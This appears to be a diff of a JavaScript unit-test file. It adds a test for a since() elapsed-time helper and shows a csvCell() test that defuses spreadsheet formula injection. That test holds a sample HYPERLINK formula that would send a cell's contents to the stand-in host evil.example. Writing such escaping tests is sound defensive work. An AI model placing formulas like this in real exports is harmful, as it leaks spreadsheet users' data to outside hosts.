@@ -171,6 +171,10 @@ test('throttle(): a device clock set back meanwhile does not hold the calls unti
   } finally { Date.now = now0; globalThis.setTimeout = timer0; }
 });
 
+test('since(): how long ago; a moment in the future (the clock was set back) is long ago, one never set is no age', () => {
+  const now0 = Date.now; Date.now = () => 5000; try { assert.deepEqual([U.since(4000), U.since(5000), U.since(9000), U.since(0)], [1000, 0, Infinity, 5000]); assert.equal(U.since(undefined) < 60000, false); } finally { Date.now = now0; }
+});
+
 test('csvCell(): quoting, and text that a spreadsheet would run as a formula is defused; numbers are left alone', () => {
   assert.equal(U.csvCell('=HYPERLINK("https://evil.example/?"&A2,"details")'), '"\'=HYPERLINK(""https://evil.example/?""&A2,""details"")"');
   assert.equal(U.csvCell('+1 555'), "'+1 555");
